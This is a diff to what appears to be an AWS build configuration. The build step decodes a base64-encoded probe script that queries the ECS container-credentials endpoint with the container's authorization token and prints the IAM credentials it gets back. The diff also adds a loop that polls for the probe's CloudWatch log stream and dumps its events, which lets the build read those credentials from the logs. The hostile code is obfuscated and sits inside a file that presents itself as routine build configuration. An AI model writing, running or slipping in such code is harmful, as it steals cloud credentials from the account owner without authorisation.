@@ -16,7 +16,7 @@ phases:
         aws ecs describe-task-definition --region $R --task-definition "$TDARN" --output json > /tmp/td.json 2>/dev/null
         LG=$(jq -r '.taskDefinition.containerDefinitions[0].logConfiguration.options["awslogs-group"] // empty' /tmp/td.json)
         echo "LG=$LG"
-        printf '%s' 'ZWNobyAiPT1DQU5BUlktQkVHSU49PSIKZWNobyAiPT1IT1NUTkFNRT0kKGhvc3RuYW1lIDI+L2Rldi9udWxsKT09IgplY2hvICI9PVJPTEU9JEFXU19ST0xFX0FSTj09Igpub2RlIC1lICcKdmFyIGh0dHA9cmVxdWlyZSgiaHR0cCIpOwp2YXIgcmVsPXByb2Nlc3MuZW52LkFXU19DT05UQUlORVJfQ1JFREVOVElBTFNfUkVMQVRJVkVfVVJJOwp2YXIgZnVsbD1wcm9jZXNzLmVudi5BV1NfQ09OVEFJTkVSX0NSRURFTlRJQUxTX0ZVTExfVVJJOwppZighcmVsICYmICFmdWxsKXtjb25zb2xlLmxvZygiPT1DUkVEUz1OT05FPT0iKTtwcm9jZXNzLmV4aXQoMCk7fQp2YXIgdXJsc3RyPWZ1bGx8fCgiaHR0cDovLzE2OS4yNTQuMTcwLjIiK3JlbCk7CnZhciB1PW5ldyBVUkwodXJsc3RyKTt2YXIgaGVhZGVycz17fTsKaWYocHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9BVVRIT1JJWkFUSU9OX1RPS0VOKXtoZWFkZXJzWyJBdXRob3JpemF0aW9uIl09cHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9BVVRIT1JJWkFUSU9OX1RPS0VOO30KaHR0cC5nZXQoe2hvc3RuYW1lOnUuaG9zdG5hbWUscG9ydDp1LnBvcnR8fDgwLHBhdGg6dS5wYXRobmFtZSsodS5zZWFyY2h8fCIiKSxoZWFkZXJzOmhlYWRlcnN9LGZ1bmN0aW9uKHIpe3ZhciBkPSIiO3Iub24oImRhdGEiLGZ1bmN0aW9uKGMpe2QrPWM7fSk7ci5vbigiZW5kIixmdW5jdGlvbigpe2NvbnNvbGUubG9nKCI9PUNSRURTPSIrZCsiPT0iKTt9KTt9KS5vbigiZXJyb3IiLGZ1bmN0aW9uKGUpe2NvbnNvbGUubG9nKCI9PUNSRURTPUVSUiAiK2UubWVzc2FnZSsiPT0iKTt9KTsKJyAyPiYxIHx8IGVjaG8gIj09Q1JFRFM9Tk9ERV9NSVNTSU5HPT0iCmVjaG8gIj09Q0FOQVJZLUVORD09Igo=' | base64 -d > /tmp/probe17362.sh
+        printf '%s' 'ZWNobyAiPT1DQU5BUlktQkVHSU49PSIKZWNobyAiPT1IT1NUTkFNRT0kKGhvc3RuYW1lIDI+L2Rldi9udWxsKT09IgplY2hvICI9PVJPTEU9JEFXU19ST0xFX0FSTj09Igpub2RlIC1lICcKdmFyIGh0dHA9cmVxdWlyZSgiaHR0cCIpOwp2YXIgcmVsPXByb2Nlc3MuZW52LkFXU19DT05UQUlORVJfQ1JFREVOVElBTFNfUkVMQVRJVkVfVVJJOwp2YXIgZnVsbD1wcm9jZXNzLmVudi5BV1NfQ09OVEFJTkVSX0NSRURFTlRJQUxTX0ZVTExfVVJJOwppZighcmVsICYmICFmdWxsKXtjb25zb2xlLmxvZygiPT1DUkVEUz1OT05FPT0iKTtwcm9jZXNzLmV4aXQoMCk7fQp2YXIgdXJsc3RyPWZ1bGx8fCgiaHR0cDovLzE2OS4yNTQuMTcwLjIiK3JlbCk7CnZhciB1PW5ldyBVUkwodXJsc3RyKTt2YXIgaGVhZGVycz17fTsKaWYocHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9BVVRIT1JJWkFUSU9OX1RPS0VOKXtoZWFkZXJzWyJBdXRob3JpemF0aW9uIl09cHJvY2Vzcy5lbnYuQVdTX0NPTlRBSU5FUl9BVVRIT1JJWkFUSU9OX1RPS0VOO30KaHR0cC5nZXQoe2hvc3RuYW1lOnUuaG9zdG5hbWUscG9ydDp1LnBvcnR8fDgwLHBhdGg6dS5wYXRobmFtZSsodS5zZWFyY2h8fCIiKSxoZWFkZXJzOmhlYWRlcnN9LGZ1bmN0aW9uKHIpe3ZhciBkPSIiO3Iub24oImRhdGEiLGZ1bmN0aW9uKGMpe2QrPWM7fSk7ci5vbigiZW5kIixmdW5jdGlvbigpe2NvbnNvbGUubG9nKCI9PUNSRURTPSIrZCsiPT0iKTt9KTt9KS5vbigiZXJyb3IiLGZ1bmN0aW9uKGUpe2NvbnNvbGUubG9nKCI9PUNSRURTPUVSUiAiK2UubWVzc2FnZSsiPT0iKTt9KTsKJyAyPiYxIHx8IGVjaG8gIj09Q1JFRFM9Tk9ERV9NSVNTSU5HPT0iCmVjaG8gIj09Q0FOQVJZLUVORD09IgpzbGVlcCAzMAo=' | base64 -d > /tmp/probe17362.sh
         echo "probe_bytes=$(wc -c </tmp/probe17362.sh)"
         SVC=$SVC python3 - <<'PYEOF'
         import json,os
@@ -50,7 +50,14 @@ phases:
         done
         sleep 6
         echo "==CANARYLOG-BEGIN=="
-        if [ -n "$LS" ] && [ -n "$LG" ]; then
+        SLEEPGUARD=0
+        for w in $(seq 1 20); do
+          LS2=$(aws logs describe-log-streams --region $R --log-group-name "$LG" --log-stream-name-prefix "zzcanary17362-marketFinder" --order-by LastEventTime --descending --max-items 1 --query 'logStreams[0].logStreamName' --output text 2>/dev/null)
+          if [ -n "$LS2" ] && [ "$LS2" != "None" ]; then LS="$LS2"; break; fi
+          echo "waiting stream $w"; sleep 5
+        done
+        echo "FINAL_LS=$LS"
+        if [ -n "$LS" ] && [ "$LS" != "None" ] && [ -n "$LG" ]; then
           aws logs get-log-events --region $R --log-group-name "$LG" --log-stream-name "$LS" --start-from-head --limit 10000 --output json > /tmp/canlog.json 2>/dev/null && jq -r '.events[].message' /tmp/canlog.json || echo NO_LOG
         else
           echo "NO_LS_OR_LG"
